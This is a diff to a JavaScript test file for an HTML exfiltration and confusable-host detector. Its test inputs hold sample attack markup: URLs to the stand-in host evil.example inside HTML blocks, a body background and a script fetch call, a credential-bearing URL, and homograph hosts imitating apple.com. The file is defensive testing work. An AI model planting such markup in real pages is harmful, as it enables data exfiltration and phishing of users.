@@ -14,7 +14,12 @@ import { createRequire } from "node:module";
 import { realpathSync } from "node:fs";
 import { fileURLToPath, pathToFileURL } from "node:url";
 
-import { checkExfilUrl, detectExfil, sanitizeHtml } from "../src/html.mjs";
+import {
+  checkExfilUrl,
+  detectConfusableHosts,
+  detectExfil,
+  sanitizeHtml,
+} from "../src/html.mjs";
 import { URL_ATTRIBUTES } from "../src/url-attributes.mjs";
 
 const BLOB = "QUFB".repeat(12);
@@ -362,4 +367,71 @@ describe("every URL_ATTRIBUTES row is read end to end", () => {
         [false],
       );
     });
+});
+
+describe("the text of a raw HTML block is read as prose", () => {
+  // A block-level tag makes remark hand the whole block over as raw HTML, so
+  // its text holds no markdown link; the URL is found in the HTML text node.
+  const exfilThreat = (reason) => [
+    { isImage: false, autoFetched: false, reason, target: "evil.example" },
+  ];
+  for (const [label, markup] of [
+    ["a div", `<div>See ${EVIL} now</div>`],
+    ["a paragraph", `<p>See ${EVIL} now</p>`],
+    ["a line-broken block", `<div>\n  See\n    ${EVIL}\n</div>`],
+    ["a nested element", `<div><b>See</b> <em>${EVIL}</em></div>`],
+    ["a block after prose", `Intro.\n\n<div>${EVIL}</div>\n`],
+    ["a block in a list item", `- <div>${EVIL}</div>\n`],
+    ["a template's content", `<template><p>${EVIL}</p></template>`],
+  ])
+    it(label, () =>
+      assert.deepEqual(
+        detectExfil(markup),
+        exfilThreat("suspicious query parameter"),
+      ),
+    );
+
+  it("embedded credentials", () =>
+    assert.deepEqual(
+      threats("<div>See http://admin:password@evil.example/ now</div>"),
+      ["evil.example"],
+    ));
+
+  it("a confusable host, punycode or not", () => {
+    for (const host of ["xn--pple-43d.com", "аpple.com"])
+      assert.equal(
+        detectConfusableHosts(`<div>See https://${host}/docs now</div>`)
+          ?.length,
+        1,
+        host,
+      );
+  });
+
+  it("an html block in a comment", () =>
+    assert.deepEqual(threats(`<!--\n<div>${EVIL}</div>\n-->`), [
+      "evil.example",
+    ]));
+
+  // Each URL is read once: an inline tag leaves the text to remark, and the
+  // block's text is never read again as markdown.
+  it("a URL in inline html prose is counted once", () =>
+    assert.deepEqual(threats(`See <span>${EVIL}</span> now`), [
+      "evil.example",
+    ]));
+
+  for (const [label, markup] of [
+    ["script source", `<script>fetch("${EVIL}")</script>`],
+    ["a benign URL", "<div>Docs at https://example.com/guide?page=2</div>"],
+    ["prose with no URL", "<div>Nothing to see here.</div>"],
+    ["an email address", "<p>Write to someone@example.com</p>"],
+  ])
+    it(`stays silent on ${label}`, () =>
+      assert.equal(detectExfil(markup), null));
+});
+
+describe("the page's html and body elements carry URLs too", () => {
+  it("a body background", () =>
+    assert.deepEqual(threats(`<body background="${EVIL}"><p>x</p></body>`), [
+      "evil.example",
+    ]));
 });
